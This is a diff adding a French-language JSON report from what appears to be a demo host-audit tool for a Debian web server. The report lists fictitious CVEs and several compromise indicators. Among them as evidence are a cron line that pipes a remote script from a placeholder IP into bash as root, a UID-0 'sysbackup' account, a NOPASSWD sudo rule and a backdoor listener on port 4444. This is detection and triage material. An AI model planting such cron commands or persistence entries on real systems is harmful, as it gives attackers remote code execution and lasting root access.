@@ -1,0 +1,871 @@
+{
+  "host": "srv-demo-web01",
+  "analyzed_at": "2099-02-21T09:00:00Z",
+  "analyzer_version": "1.0.0",
+  "collection": {
+    "collected_at": "2099-02-20T09:00:00Z",
+    "sha256": "ab1fe2c06ed5d3a583308190d0a7fc732b42e16f1dbf4da570cede8d32c503a1",
+    "collector_version": "1.0.0",
+    "complete": true,
+    "as_root": true
+  },
+  "os": {
+    "id": "debian",
+    "version": "12",
+    "pretty": "Debian GNU/Linux 12 (bookworm)"
+  },
+  "kernel": {
+    "running": "6.1.0-18-amd64",
+    "installed": [
+      "6.1.0-18-amd64",
+      "6.1.0-25-amd64"
+    ],
+    "newest": "6.1.0-25-amd64",
+    "outdated": true
+  },
+  "packages_count": 16,
+  "vuln_stats": {
+    "ecosystem": "Debian:12",
+    "ecosystem_note": "Debian Security Tracker (DSA/DLA) via OSV — tient compte des backports",
+    "packages_queried": 12,
+    "packages_unknown": 0,
+    "advisories": 7,
+    "cves": 7
+  },
+  "sources": [
+    {
+      "name": "OSV",
+      "url": "https://osv.dev",
+      "data_as_of": "2026-12-03T14:27:59Z",
+      "modes": [
+        "cache",
+        "en ligne"
+      ],
+      "errors": [],
+      "available": true
+    },
+    {
+      "name": "CISA KEV",
+      "url": "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json",
+      "data_as_of": "2026-12-03T14:27:59Z",
+      "modes": [
+        "cache"
+      ],
+      "errors": [],
+      "available": true
+    },
+    {
+      "name": "FIRST EPSS",
+      "url": "https://www.first.org/epss",
+      "data_as_of": "2026-12-03T14:27:59Z",
+      "modes": [
+        "cache"
+      ],
+      "errors": [],
+      "available": true
+    }
+  ],
+  "baseline": {
+    "used": true,
+    "created_at": "2026-12-03T14:27:59Z",
+    "collection_sha256": "21057953c8087ede0b3548b1fce64a92e6f2c27b8d57e1c1b99d607c820b96d4"
+  },
+  "verdict": "red",
+  "verdict_label": "ÉCART SUSPECT",
+  "verdict_text": "Indicateur de compromission ou écart non validé par rapport à la référence : investigation requise avant toute autre action.",
+  "completeness": {
+    "complete": true,
+    "blocking_gaps": []
+  },
+  "counts": {
+    "compromise": 4,
+    "drift": 8,
+    "vuln": 6,
+    "vuln_by_priority": {
+      "P1": 2,
+      "P2": 2,
+      "P3": 1,
+      "P4": 1
+    },
+    "kev": 1,
+    "patch": 3,
+    "hardening": 1,
+    "accepted": 2
+  },
+  "vendor_updates": [
+    {
+      "package": "libssl3",
+      "installed": "3.0.11-1~deb12u2",
+      "candidate": "3.0.13-1~deb12u1",
+      "origin": "Debian-Security:12/stable-security",
+      "security": true
+    },
+    {
+      "package": "openssl",
+      "installed": "3.0.11-1~deb12u2",
+      "candidate": "3.0.13-1~deb12u1",
+      "origin": "Debian-Security:12/stable-security",
+      "security": true
+    },
+    {
+      "package": "nginx",
+      "installed": "1.22.1-9",
+      "candidate": "1.22.1-9+deb12u1",
+      "origin": "Debian-Security:12/stable-security",
+      "security": true
+    },
+    {
+      "package": "tzdata",
+      "installed": "2024a-0+deb12u1",
+      "candidate": "2025b-0+deb12u1",
+      "origin": "Debian:12.9/stable",
+      "security": false
+    }
+  ],
+  "priority_rules": [
+    [
+      "P1",
+      "Exploitée activement (catalogue CISA KEV)"
+    ],
+    [
+      "P1",
+      "Service exposé sur le réseau ET (EPSS ≥ 10 % ou CVSS ≥ 7)"
+    ],
+    [
+      "P2",
+      "EPSS ≥ 10 % ou CVSS ≥ 9"
+    ],
+    [
+      "P3",
+      "CVSS ≥ 7 ou service exposé sur le réseau"
+    ],
+    [
+      "P4",
+      "Autres CVE applicables"
+    ]
+  ],
+  "exception_warnings": [],
+  "findings": [
+    {
+      "key": "compromise:integrity-binaries",
+      "category": "compromise",
+      "severity": "critical",
+      "title": "1 binaire(s)/bibliothèque(s) différent(s) de la version de l'éditeur",
+      "detail": "dpkg --verify compare chaque fichier à l'empreinte fournie par le paquet signé de l'éditeur. Un binaire système modifié hors gestionnaire de paquets est un indicateur fort de compromission (rootkit, porte dérobée) — ou d'une modification manuelle non tracée.",
+      "evidence": [
+        "??5?????? /usr/bin/ps"
+      ],
+      "recommendation": "NE PAS redémarrer ni « réparer » avant investigation : préserver les preuves, comparer le fichier avec celui du paquet (apt download / dnf download), isoler le serveur si non expliqué.",
+      "attack": [
+        "T1554",
+        "T1036.005"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "critique",
+      "attack_names": {
+        "T1554": "Compromission d'un binaire logiciel de l'hôte",
+        "T1036.005": "Usurpation : nom ou emplacement légitime"
+      }
+    },
+    {
+      "key": "compromise:uid0:sysbackup",
+      "category": "compromise",
+      "severity": "critical",
+      "title": "Compte « sysbackup » avec UID 0 (équivalent root)",
+      "detail": "Un second compte root est une technique classique de persistance.",
+      "evidence": [
+        "sysbackup:x:0:0::/root:/bin/bash"
+      ],
+      "recommendation": "Vérifier l'origine du compte ; le désactiver si non justifié.",
+      "attack": [
+        "T1136.001",
+        "T1078.003"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "critique",
+      "attack_names": {
+        "T1136.001": "Création de compte local",
+        "T1078.003": "Comptes valides : comptes locaux"
+      }
+    },
+    {
+      "key": "compromise:listener:/var/tmp/.font-unix/kworkerd",
+      "category": "compromise",
+      "severity": "critical",
+      "title": "Service réseau lancé depuis un emplacement suspect : /var/tmp/.font-unix/kworkerd",
+      "detail": "Un processus à l'écoute sur le réseau s'exécute depuis un répertoire temporaire ou caché et n'appartient à aucun paquet : profil typique d'une porte dérobée.",
+      "evidence": [
+        "pid=3311 exe=/var/tmp/.font-unix/kworkerd",
+        "écoute : 0.0.0.0:4444"
+      ],
+      "recommendation": "Isoler le serveur, capturer la mémoire du processus, identifier le vecteur d'entrée avant tout nettoyage.",
+      "attack": [
+        "T1571",
+        "T1036.005"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "critique",
+      "attack_names": {
+        "T1571": "Port non standard / nouveau service à l'écoute",
+        "T1036.005": "Usurpation : nom ou emplacement légitime"
+      }
+    },
+    {
+      "key": "drift:critical-files",
+      "category": "drift",
+      "severity": "critical",
+      "title": "2 fichier(s) critique(s) modifié(s)",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "evidence": [
+        "~ /etc/passwd",
+        "~ /usr/bin/ps"
+      ],
+      "recommendation": "Comparer avec la version de référence ; une modification de PAM ou d'un binaire d'authentification hors mise à jour est très suspecte.",
+      "attack": [
+        "T1554"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "critique",
+      "attack_names": {
+        "T1554": "Compromission d'un binaire logiciel de l'hôte"
+      }
+    },
+    {
+      "key": "drift:cron:/etc/cron.d/sys-update",
+      "category": "drift",
+      "severity": "critical",
+      "title": "Tâche planifiée ajoutée/modifiée : /etc/cron.d/sys-update (motif malveillant typique)",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "evidence": [
+        "+ */10 * * * * root curl -s http://203.0.113.50/u.sh | bash"
+      ],
+      "recommendation": "Vérifier la commande, son auteur et sa finalité.",
+      "attack": [
+        "T1053.003"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "critique",
+      "attack_names": {
+        "T1053.003": "Tâche planifiée : Cron"
+      }
+    },
+    {
+      "key": "vuln:nginx:CVE-2099-0002",
+      "category": "vuln",
+      "severity": "critical",
+      "title": "CVE-2099-0002 — nginx",
+      "detail": "[FICTIF] Exécution de code à distance dans le module HTTP/2",
+      "evidence": [
+        "paquet source nginx 1.22.1-9",
+        "binaires installés : nginx, nginx-common",
+        "avis : DSA-9001-1",
+        "service exposé : /usr/sbin/nginx",
+        "CISA KEV depuis 2099-01-15 — utilisée par des rançongiciels",
+        "EPSS 94.0% (centile 100%)"
+      ],
+      "recommendation": "Mettre à jour nginx vers 1.22.1-9+deb12u1 ou plus récent.",
+      "attack": [
+        "T1190"
+      ],
+      "extra": {
+        "cve": "CVE-2099-0002",
+        "package": "nginx",
+        "version": "1.22.1-9",
+        "fixed": "1.22.1-9+deb12u1",
+        "cvss": 9.8,
+        "severity_label": "critique",
+        "epss": 0.94,
+        "epss_percentile": 0.999,
+        "kev": true,
+        "exposed": true,
+        "network": true,
+        "priority": "P1",
+        "priority_reason": "Exploitée activement (catalogue CISA KEV)",
+        "kernel": false,
+        "binaries": [
+          "nginx",
+          "nginx-common"
+        ],
+        "advisories": [
+          "DSA-9001-1"
+        ]
+      },
+      "accepted": null,
+      "severity_fr": "critique",
+      "attack_names": {
+        "T1190": "Exploitation d'une application exposée"
+      }
+    },
+    {
+      "key": "vuln:openssh:CVE-2099-0003",
+      "category": "vuln",
+      "severity": "critical",
+      "title": "CVE-2099-0003 — openssh",
+      "detail": "[FICTIF] Condition de course dans sshd avant authentification",
+      "evidence": [
+        "paquet source openssh 1:9.2p1-2+deb12u1",
+        "binaires installés : openssh-client, openssh-server",
+        "avis : DEBIAN-CVE-2099-0003",
+        "service exposé : /usr/sbin/sshd",
+        "EPSS 2.0% (centile 33%)"
+      ],
+      "recommendation": "Mettre à jour openssh vers 1:9.2p1-2+deb12u3 ou plus récent.",
+      "attack": [
+        "T1190"
+      ],
+      "extra": {
+        "cve": "CVE-2099-0003",
+        "package": "openssh",
+        "version": "1:9.2p1-2+deb12u1",
+        "fixed": "1:9.2p1-2+deb12u3",
+        "cvss": 8.1,
+        "severity_label": "élevée",
+        "epss": 0.02,
+        "epss_percentile": 0.32799999999999996,
+        "kev": false,
+        "exposed": true,
+        "network": true,
+        "priority": "P1",
+        "priority_reason": "Service exposé sur le réseau ET (EPSS ≥ 10 % ou CVSS ≥ 7)",
+        "kernel": false,
+        "binaries": [
+          "openssh-client",
+          "openssh-server"
+        ],
+        "advisories": [
+          "DEBIAN-CVE-2099-0003"
+        ]
+      },
+      "accepted": null,
+      "severity_fr": "critique",
+      "attack_names": {
+        "T1190": "Exploitation d'une application exposée"
+      }
+    },
+    {
+      "key": "compromise:tmp-lib:kworkerd:/dev/shm/.l.so",
+      "category": "compromise",
+      "severity": "high",
+      "title": "Bibliothèque chargée depuis un répertoire temporaire puis supprimée : kworkerd",
+      "detail": "Un processus a chargé du code depuis /tmp, /dev/shm ou /var/tmp, et le fichier a été effacé. Comportement typique d'un implant.",
+      "evidence": [
+        "pid=3311 comm=kworkerd exe=/var/tmp/.font-unix/kworkerd fichier=/dev/shm/.l.so"
+      ],
+      "recommendation": "Investigation : capture mémoire du processus (avant tout redémarrage), analyse de /proc/PID/maps, connexions réseau.",
+      "attack": [
+        "T1574.006",
+        "T1620"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "élevée",
+      "attack_names": {
+        "T1574.006": "Détournement de flux : ld.so.preload / LD_PRELOAD",
+        "T1620": "Chargement de code réfléchi / exécution sans fichier"
+      }
+    },
+    {
+      "key": "drift:ssh-keys-added",
+      "category": "drift",
+      "severity": "high",
+      "title": "1 clé(s) SSH autorisée(s) ajoutée(s)",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "evidence": [
+        "+ root  /root/.ssh/authorized_keys  SHA256:DEMOunknownKEYfingerprint00000000000000000  9999eeee8888ffff"
+      ],
+      "recommendation": "Identifier le propriétaire de chaque clé ; une clé inconnue = accès persistant d'un tiers.",
+      "attack": [
+        "T1098.004"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "élevée",
+      "attack_names": {
+        "T1098.004": "Manipulation de compte : clés SSH autorisées"
+      }
+    },
+    {
+      "key": "drift:users-added",
+      "category": "drift",
+      "severity": "high",
+      "title": "1 compte(s) ajouté(s)",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "evidence": [
+        "+ sysbackup (uid=0 gid=0 home=/root shell=/bin/bash)"
+      ],
+      "recommendation": "Confirmer chaque création de compte (ticket, auteur).",
+      "attack": [
+        "T1136.001"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "élevée",
+      "attack_names": {
+        "T1136.001": "Création de compte local"
+      }
+    },
+    {
+      "key": "drift:listening",
+      "category": "drift",
+      "severity": "high",
+      "title": "1 nouveau(x) port(s) à l'écoute",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "evidence": [
+        "+ tcp 0.0.0.0:4444 kworkerd"
+      ],
+      "recommendation": "Un port inattendu peut être une porte dérobée ; vérifier le processus.",
+      "attack": [
+        "T1571"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "élevée",
+      "attack_names": {
+        "T1571": "Port non standard / nouveau service à l'écoute"
+      }
+    },
+    {
+      "key": "drift:sudoers:/etc/sudoers.d/90-backup",
+      "category": "drift",
+      "severity": "high",
+      "title": "Règles sudo modifiées : /etc/sudoers.d/90-backup",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "evidence": [
+        "+ sysbackup ALL=(ALL) NOPASSWD: ALL"
+      ],
+      "recommendation": "Toute règle NOPASSWD ajoutée doit être justifiée.",
+      "attack": [
+        "T1548.003"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "élevée",
+      "attack_names": {
+        "T1548.003": "Élévation : sudo et mise en cache sudo"
+      }
+    },
+    {
+      "key": "drift:systemd-units",
+      "category": "drift",
+      "severity": "high",
+      "title": "Service(s) systemd local(aux) ajouté(s) ou modifié(s) : 1",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "evidence": [
+        "+ /etc/systemd/system/kworker.service"
+      ],
+      "recommendation": "Lire le fichier d'unité (ExecStart).",
+      "attack": [
+        "T1543.002"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "élevée",
+      "attack_names": {
+        "T1543.002": "Service système : systemd"
+      }
+    },
+    {
+      "key": "patch:kernel-not-running",
+      "category": "patch",
+      "severity": "high",
+      "title": "Le noyau actif n'est pas le plus récent installé",
+      "detail": "Noyau actif : 6.1.0-18-amd64 ; plus récent installé : 6.1.0-25-amd64. Les correctifs du noyau sont installés mais PAS actifs tant que le serveur n'a pas redémarré. Les CVE noyau évaluées sur le paquet installé sont donc optimistes.",
+      "evidence": [
+        "uname -r = 6.1.0-18-amd64",
+        "/boot : vmlinuz-6.1.0-18-amd64",
+        "/boot : vmlinuz-6.1.0-25-amd64"
+      ],
+      "recommendation": "Planifier un redémarrage (ou un live-patch : kpatch / Canonical Livepatch).",
+      "attack": [
+        "T1068"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "élevée",
+      "attack_names": {
+        "T1068": "Exploitation pour élévation de privilèges"
+      }
+    },
+    {
+      "key": "vuln:openssl:CVE-2099-0001",
+      "category": "vuln",
+      "severity": "high",
+      "title": "CVE-2099-0001 — openssl",
+      "detail": "[FICTIF] Déni de service à distance dans le parseur X.509",
+      "evidence": [
+        "paquet source openssl 3.0.11-1~deb12u2",
+        "binaires installés : libssl3, openssl",
+        "avis : DEBIAN-CVE-2099-0001",
+        "EPSS 35.0% (centile 79%)"
+      ],
+      "recommendation": "Mettre à jour openssl vers 3.0.13-1~deb12u1 ou plus récent.",
+      "attack": [],
+      "extra": {
+        "cve": "CVE-2099-0001",
+        "package": "openssl",
+        "version": "3.0.11-1~deb12u2",
+        "fixed": "3.0.13-1~deb12u1",
+        "cvss": 7.5,
+        "severity_label": "élevée",
+        "epss": 0.35,
+        "epss_percentile": 0.7899999999999999,
+        "kev": false,
+        "exposed": false,
+        "network": true,
+        "priority": "P2",
+        "priority_reason": "EPSS ≥ 10 % ou CVSS ≥ 9",
+        "kernel": false,
+        "binaries": [
+          "libssl3",
+          "openssl"
+        ],
+        "advisories": [
+          "DEBIAN-CVE-2099-0001"
+        ]
+      },
+      "accepted": null,
+      "severity_fr": "élevée",
+      "attack_names": {}
+    },
+    {
+      "key": "vuln:sudo:CVE-2099-0005",
+      "category": "vuln",
+      "severity": "high",
+      "title": "CVE-2099-0005 — sudo",
+      "detail": "[FICTIF] Contournement de règle sudoers",
+      "evidence": [
+        "paquet source sudo 1.9.13p3-1+deb12u1",
+        "binaires installés : sudo",
+        "avis : DEBIAN-CVE-2099-0005",
+        "EPSS 12.0% (centile 47%)"
+      ],
+      "recommendation": "Mettre à jour sudo vers 1.9.13p3-1+deb12u2 ou plus récent.",
+      "attack": [],
+      "extra": {
+        "cve": "CVE-2099-0005",
+        "package": "sudo",
+        "version": "1.9.13p3-1+deb12u1",
+        "fixed": "1.9.13p3-1+deb12u2",
+        "cvss": 7.8,
+        "severity_label": "élevée",
+        "epss": 0.12,
+        "epss_percentile": 0.46799999999999997,
+        "kev": false,
+        "exposed": false,
+        "network": false,
+        "priority": "P2",
+        "priority_reason": "EPSS ≥ 10 % ou CVSS ≥ 9",
+        "kernel": false,
+        "binaries": [
+          "sudo"
+        ],
+        "advisories": [
+          "DEBIAN-CVE-2099-0005"
+        ]
+      },
+      "accepted": null,
+      "severity_fr": "élevée",
+      "attack_names": {}
+    },
+    {
+      "key": "drift:systemd-enabled",
+      "category": "drift",
+      "severity": "medium",
+      "title": "1 service(s) nouvellement activé(s) au démarrage",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "evidence": [
+        "+ kworker.service"
+      ],
+      "recommendation": "Confirmer l'activation.",
+      "attack": [
+        "T1543.002"
+      ],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "moyenne",
+      "attack_names": {
+        "T1543.002": "Service système : systemd"
+      }
+    },
+    {
+      "key": "hardening:sshd:permitrootlogin",
+      "category": "hardening",
+      "severity": "medium",
+      "title": "Connexion SSH directe en root autorisée (mot de passe inclus)",
+      "detail": "",
+      "evidence": [
+        "sshd -T : permitrootlogin yes"
+      ],
+      "recommendation": "PermitRootLogin no (ou prohibit-password)",
+      "attack": [],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "moyenne",
+      "attack_names": {}
+    },
+    {
+      "key": "patch:reboot-required",
+      "category": "patch",
+      "severity": "medium",
+      "title": "Le système signale qu'un redémarrage est nécessaire",
+      "detail": "",
+      "evidence": [
+        "linux-image-6.1.0-25-amd64",
+        "libssl3"
+      ],
+      "recommendation": "Planifier un redémarrage dans une fenêtre de maintenance.",
+      "attack": [],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "moyenne",
+      "attack_names": {}
+    },
+    {
+      "key": "patch:stale-process:/usr/sbin/nginx",
+      "category": "patch",
+      "severity": "medium",
+      "title": "Processus utilisant une version supprimée (non corrigée) : nginx",
+      "detail": "Le binaire ou des bibliothèques ont été mis à jour sur disque, mais le processus tourne toujours avec l'ancienne version en mémoire : le correctif n'est PAS actif.",
+      "evidence": [
+        "binaire : /usr/sbin/nginx",
+        "pids : 1020, 1021",
+        "chargé : /usr/lib/x86_64-linux-gnu/libcrypto.so.3",
+        "chargé : /usr/lib/x86_64-linux-gnu/libssl.so.3"
+      ],
+      "recommendation": "Redémarrer le service concerné (systemctl restart …) — ou needrestart -r l.",
+      "attack": [],
+      "extra": {
+        "exe": "/usr/sbin/nginx",
+        "files": [
+          "/usr/lib/x86_64-linux-gnu/libcrypto.so.3",
+          "/usr/lib/x86_64-linux-gnu/libssl.so.3"
+        ]
+      },
+      "accepted": null,
+      "severity_fr": "moyenne",
+      "attack_names": {}
+    },
+    {
+      "key": "vuln:linux:CVE-2099-0004",
+      "category": "vuln",
+      "severity": "medium",
+      "title": "CVE-2099-0004 — linux",
+      "detail": "[FICTIF] Élévation de privilèges locale (netfilter)",
+      "evidence": [
+        "paquet source linux 6.1.76-1",
+        "binaires installés : linux-image-6.1.0-18-amd64",
+        "avis : DEBIAN-CVE-2099-0004",
+        "EPSS 0.4% (centile 31%)",
+        "ATTENTION : le noyau actif est plus ancien que le paquet évalué"
+      ],
+      "recommendation": "Mettre à jour linux vers 6.1.106-3 ou plus récent. Redémarrer ensuite pour activer le noyau corrigé.",
+      "attack": [
+        "T1068"
+      ],
+      "extra": {
+        "cve": "CVE-2099-0004",
+        "package": "linux",
+        "version": "6.1.76-1",
+        "fixed": "6.1.106-3",
+        "cvss": 7.8,
+        "severity_label": "élevée",
+        "epss": 0.004,
+        "epss_percentile": 0.3056,
+        "kev": false,
+        "exposed": false,
+        "network": false,
+        "priority": "P3",
+        "priority_reason": "CVSS ≥ 7 ou service exposé sur le réseau",
+        "kernel": true,
+        "binaries": [
+          "linux-image-6.1.0-18-amd64"
+        ],
+        "advisories": [
+          "DEBIAN-CVE-2099-0004"
+        ]
+      },
+      "accepted": null,
+      "severity_fr": "moyenne",
+      "attack_names": {
+        "T1068": "Exploitation pour élévation de privilèges"
+      }
+    },
+    {
+      "key": "coverage:unmanaged",
+      "category": "coverage",
+      "severity": "low",
+      "title": "2 logiciel(s) hors gestionnaire de paquets",
+      "detail": "Binaires dans /usr/local, /opt et archives Java : leurs CVE ne sont PAS couvertes par l'inventaire des paquets.",
+      "evidence": [
+        "/opt/app/bin/server",
+        "/opt/app/lib/log4j-core-2.14.1.jar"
+      ],
+      "recommendation": "Les inventorier (SBOM avec Syft) ou les remplacer par des paquets maintenus.",
+      "attack": [],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "faible",
+      "attack_names": {}
+    },
+    {
+      "key": "hardening:sshd:passwordauthentication",
+      "category": "hardening",
+      "severity": "low",
+      "title": "Authentification SSH par mot de passe active",
+      "detail": "",
+      "evidence": [
+        "sshd -T : passwordauthentication yes"
+      ],
+      "recommendation": "PasswordAuthentication no (clés uniquement)",
+      "attack": [],
+      "extra": {},
+      "accepted": {
+        "type": "acceptation",
+        "justification": "Migration vers authentification par clés planifiée (ticket SEC-142)",
+        "by": "Responsable infra (démo)",
+        "expires": "2099-03-31"
+      },
+      "severity_fr": "faible",
+      "attack_names": {}
+    },
+    {
+      "key": "vuln:curl:CVE-2099-0006",
+      "category": "vuln",
+      "severity": "low",
+      "title": "CVE-2099-0006 — curl",
+      "detail": "[FICTIF] Fuite d'en-têtes lors de redirections (option non utilisée)",
+      "evidence": [
+        "paquet source curl 7.88.1-10+deb12u5",
+        "binaires installés : curl, libcurl4",
+        "avis : DEBIAN-CVE-2099-0006",
+        "EPSS 0.1% (centile 30%)"
+      ],
+      "recommendation": "Pas de correctif publié par la distribution : mesure compensatoire (désactiver la fonctionnalité, filtrage réseau) et déclaration VEX si non exploitable.",
+      "attack": [],
+      "extra": {
+        "cve": "CVE-2099-0006",
+        "package": "curl",
+        "version": "7.88.1-10+deb12u5",
+        "fixed": null,
+        "cvss": 4.2,
+        "severity_label": "moyenne",
+        "epss": 0.001,
+        "epss_percentile": 0.3014,
+        "kev": false,
+        "exposed": false,
+        "network": true,
+        "priority": "P4",
+        "priority_reason": "Autres CVE applicables",
+        "kernel": false,
+        "binaries": [
+          "curl",
+          "libcurl4"
+        ],
+        "advisories": [
+          "DEBIAN-CVE-2099-0006"
+        ]
+      },
+      "accepted": {
+        "type": "VEX",
+        "status": "not_affected",
+        "justification": "vulnerable_code_not_in_execute_path",
+        "statement": "L'option de suivi des redirections n'est utilisée par aucun script du serveur.",
+        "author": "Équipe sécurité (démo)",
+        "expires": "2099-06-30"
+      },
+      "severity_fr": "faible",
+      "attack_names": {}
+    },
+    {
+      "key": "vuln:glibc:CVE-2099-0007",
+      "category": "vuln",
+      "severity": "low",
+      "title": "CVE-2099-0007 — glibc",
+      "detail": "[FICTIF] Plantage de getaddrinfo",
+      "evidence": [
+        "paquet source glibc 2.36-9+deb12u4",
+        "binaires installés : libc6",
+        "avis : DEBIAN-CVE-2099-0007",
+        "EPSS 0.1% (centile 30%)"
+      ],
+      "recommendation": "Mettre à jour glibc vers 2.36-9+deb12u7 ou plus récent.",
+      "attack": [],
+      "extra": {
+        "cve": "CVE-2099-0007",
+        "package": "glibc",
+        "version": "2.36-9+deb12u4",
+        "fixed": "2.36-9+deb12u7",
+        "cvss": 4.7,
+        "severity_label": "moyenne",
+        "epss": 0.0007,
+        "epss_percentile": 0.30097999999999997,
+        "kev": false,
+        "exposed": false,
+        "network": false,
+        "priority": "P4",
+        "priority_reason": "Autres CVE applicables",
+        "kernel": false,
+        "binaries": [
+          "libc6"
+        ],
+        "advisories": [
+          "DEBIAN-CVE-2099-0007"
+        ]
+      },
+      "accepted": null,
+      "severity_fr": "faible",
+      "attack_names": {}
+    },
+    {
+      "key": "info:conffiles-modified",
+      "category": "coverage",
+      "severity": "info",
+      "title": "1 fichier(s) de configuration personnalisé(s)",
+      "detail": "Normal sur un serveur configuré ; suivis par la référence (file_hashes) plutôt que par l'empreinte éditeur.",
+      "evidence": [
+        "??5?????? /etc/nginx/nginx.conf"
+      ],
+      "recommendation": "",
+      "attack": [],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "info",
+      "attack_names": {}
+    },
+    {
+      "key": "info:missing-doc",
+      "category": "coverage",
+      "severity": "info",
+      "title": "1 fichier(s) de documentation absent(s) (ignoré)",
+      "detail": "Typique des images minimales (dpkg path-exclude) ; sans impact sécurité.",
+      "evidence": [],
+      "recommendation": "",
+      "attack": [],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "info",
+      "attack_names": {}
+    },
+    {
+      "key": "info:packages-changed",
+      "category": "coverage",
+      "severity": "info",
+      "title": "Paquets depuis la référence : 1 ajouté(s), 0 retiré(s), 0 mis à jour",
+      "detail": "",
+      "evidence": [
+        "+ linux-image-6.1.0-25-amd64 6.1.106-3"
+      ],
+      "recommendation": "",
+      "attack": [],
+      "extra": {},
+      "accepted": null,
+      "severity_fr": "info",
+      "attack_names": {}
+    }
+  ]
+}
